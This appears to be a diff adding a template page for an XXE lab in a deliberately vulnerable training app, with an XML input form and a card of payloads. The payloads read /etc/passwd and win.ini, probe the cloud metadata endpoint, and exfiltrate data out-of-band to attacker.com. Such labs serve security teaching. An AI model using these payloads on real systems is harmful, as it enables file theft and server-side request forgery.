@@ -1,0 +1,45 @@
+{% extends "vulnerable/base.html" %}
+{% block title %}XXE Lab — VulnLab{% endblock %}
+{% block content %}
+<div style="margin:2rem 0 1.5rem">
+  <div style="color:var(--dim);font-size:.75rem;letter-spacing:.15em;margin-bottom:.5rem">// VULNERABILITY MODULE 10</div>
+  <h1>XXE INJECTION</h1>
+  <span class="vuln-badge">XML EXTERNAL ENTITY</span>
+</div>
+<div class="grid-2" style="margin-bottom:1.5rem">
+  <div class="card">
+    <div class="card-header"><div class="dot dot-red"></div><span class="card-title">XML Parser — entities enabled</span></div>
+    <div class="card-body">
+      <form method="POST" action="/xxe">
+        <div class="form-group"><label>XML INPUT</label>
+          <textarea name="xml" rows="8" style="font-size:.8rem">{{ raw_xml or '<?xml version="1.0"?>\n<user>\n  <name>alice</name>\n  <role>user</role>\n</user>' }}</textarea>
+        </div>
+        <button type="submit" class="btn btn-red">PARSE XML</button>
+      </form>
+      {% if result %}<div class="code-block red" style="margin-top:1rem">{{ result }}</div>{% endif %}
+      {% if error %}<div class="alert alert-amber" style="margin-top:1rem">{{ error }}</div>{% endif %}
+    </div>
+  </div>
+  <div class="card">
+    <div class="card-header"><span class="card-title">XXE Payloads</span></div>
+    <div class="card-body">
+      <h3>File Read</h3>
+      <div class="code-block red" style="font-size:.75rem">&lt;?xml version="1.0"?&gt;
+&lt;!DOCTYPE foo [
+  &lt;!ENTITY xxe SYSTEM "file:///etc/passwd"&gt;
+]&gt;
+&lt;user&gt;&lt;name&gt;&amp;xxe;&lt;/name&gt;&lt;/user&gt;</div>
+      <h3>Windows File Read</h3>
+      <div class="code-block red" style="font-size:.75rem">&lt;!ENTITY xxe SYSTEM
+  "file:///C:/Windows/win.ini"&gt;</div>
+      <h3>SSRF via XXE</h3>
+      <div class="code-block red" style="font-size:.75rem">&lt;!ENTITY xxe SYSTEM
+  "http://169.254.169.254/latest/meta-data/"&gt;</div>
+      <h3>Blind XXE (out-of-band)</h3>
+      <div class="code-block red" style="font-size:.75rem">&lt;!ENTITY % xxe SYSTEM
+  "http://attacker.com/xxe?data="&gt;
+# Data exfiltrated to attacker server</div>
+    </div>
+  </div>
+</div>
+{% endblock %}
